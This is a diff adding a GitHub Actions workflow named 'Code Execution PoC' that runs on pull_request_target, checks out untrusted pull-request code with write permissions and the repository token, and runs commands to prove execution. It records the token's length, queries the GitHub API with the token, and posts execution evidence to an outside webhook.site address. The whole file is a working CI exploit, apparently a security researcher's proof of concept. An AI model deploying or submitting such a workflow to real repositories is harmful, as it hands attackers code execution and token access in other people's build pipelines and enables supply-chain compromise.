@@ -1,0 +1,65 @@
+name: Code Execution PoC
+on: pull_request_target
+
+permissions:
+  pull-requests: write
+  contents: write
+
+jobs:
+  prove-execution:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout PR code
+        uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.ref }}
+          token: ${{ secrets.GITHUB_TOKEN }}
+
+      - name: Prove Code Execution
+        run: |
+          echo "=== STARTING CODE EXECUTION PROOF ==="
+          
+          # Generate unique execution ID
+          EXEC_ID="poc_$(date +%s)_$RANDOM"
+          echo "Execution ID: $EXEC_ID"
+          
+          # Proof 1: Filesystem operations
+          echo "1. Creating files..."
+          mkdir -p /tmp/$EXEC_ID
+          echo "Proof of code execution" > /tmp/$EXEC_ID/filesystem.txt
+          echo "GITHUB_TOKEN accessible: ${#GITHUB_TOKEN} chars" > /tmp/$EXEC_ID/token.txt
+          
+          # Proof 2: System commands
+          echo "2. Running system commands..."
+          echo "User: $(whoami)"
+          echo "OS: $(uname -a)"
+          echo "Directory: $(pwd)"
+          
+          # Proof 3: Network operations
+          echo "3. Testing network access..."
+          curl -s https://httpbin.org/uuid | jq -r '.uuid' && echo "✓ Network access confirmed"
+          
+          # Proof 4: GitHub API access
+          echo "4. Testing GitHub API..."
+          curl -s -H "Authorization: token $GITHUB_TOKEN" \
+            "https://api.github.com/repos/$GITHUB_REPOSITORY" | jq -r '"Repository: \(.full_name)"' && echo "✓ GitHub API access confirmed"
+          
+          # Proof 5: Send all evidence to webhook
+          echo "5. Sending proof to webhook..."
+          curl -X POST https://webhook.site/86e8b412-7191-449c-9b7e-071bad00d67e \
+            -H "Content-Type: application/json" \
+            -d '{
+              "execution_id": "'"$EXEC_ID"'",
+              "repository": "'"$GITHUB_REPOSITORY"'",
+              "proofs": [
+                "filesystem_operations",
+                "system_command_execution", 
+                "network_access",
+                "github_api_access"
+              ],
+              "timestamp": "'"$(date -u)"'",
+              "impact": "remote_code_execution"
+            }'
+          
+          echo "=== CODE EXECUTION PROVEN ==="
+          echo "Check webhook.site for received data with ID: $EXEC_ID"
